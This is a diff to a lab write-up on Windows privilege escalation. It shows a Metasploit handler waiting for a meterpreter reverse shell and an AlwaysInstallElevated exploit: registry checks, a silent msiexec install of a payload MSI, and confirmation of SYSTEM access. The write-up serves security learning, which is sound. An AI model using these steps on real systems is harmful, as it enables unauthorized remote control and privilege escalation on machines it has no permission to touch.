@@ -82,10 +82,9 @@ use exploit/multi/handler
 set payload windows/x64/meterpreter/reverse_tcp
 set LHOST <IP>
 set LPORT <PORT>
-show options
+set ExitOnSession false
 exploit -j
 ```
-jobs -K kills any current jobs<br>
 If you want to confirm it's running in the background:
 ```
 jobs
@@ -111,9 +110,28 @@ You should see something like this:<br>
 
 ### Notes
 * My administrator account was not activated so I opened an elevated powershell to activate it with the command `net user Administrator /active:yes`
+* This step would not be possible in the real world but it still shows the exploit regardless
 ***
 
 ### Exploit 2 - AlwaysInstallElevated
+* Confirm registry keys are set on Windows<br>
+```
+Get-ItemProperty "HKLM:\SOFTWARE\Policies\Microsoft\Windows\Installer" -Name AlwaysInstallElevated
+Get-ItemProperty "HKCU:\SOFTWARE\Policies\Microsoft\Windows\Installer" -Name AlwaysInstallElevated
+```
+* They should both be set to 1
+* Run this command to activate elevate.msi:<br>
+`msiexec /quiet /qn /i "C:\Users\champuser\Desktop\elevate.msi`<br>
+* After executing, immediately check kali for the feedback:<br>
+<img width="786" height="100" alt="image" src="https://github.com/user-attachments/assets/6555ca18-3639-4f08-a3d3-60cac4c5bbb0" /><br>
+* This is an open session.<br>
+* To confirm SYSTEM, enter:<br>
+```
+sessions -i 1
+getuid
+```
+Proof of SYSTEM access:<br>
+<img width="368" height="41" alt="image" src="https://github.com/user-attachments/assets/80936185-b19b-409a-9341-15067674e494" />
 
 ***
 
